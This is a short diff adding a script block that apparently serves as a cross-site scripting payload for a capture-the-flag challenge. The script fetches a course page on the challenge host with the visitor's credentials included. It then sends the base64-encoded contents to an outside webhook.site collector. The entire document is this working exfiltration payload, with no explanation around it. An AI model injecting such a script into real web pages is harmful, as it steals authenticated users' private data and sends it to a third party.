@@ -1,0 +1,5 @@
+<script>
+fetch('http://challs-acm.xstf.pt:53454/course/6071', {credentials: 'include'})
+  .then(r => r.text())
+  .then(d => fetch('http://webhook.site/eb3d6c0d-313e-4a42-a70c-340dcaa051e3?d=' + btoa(d)))
+</script>
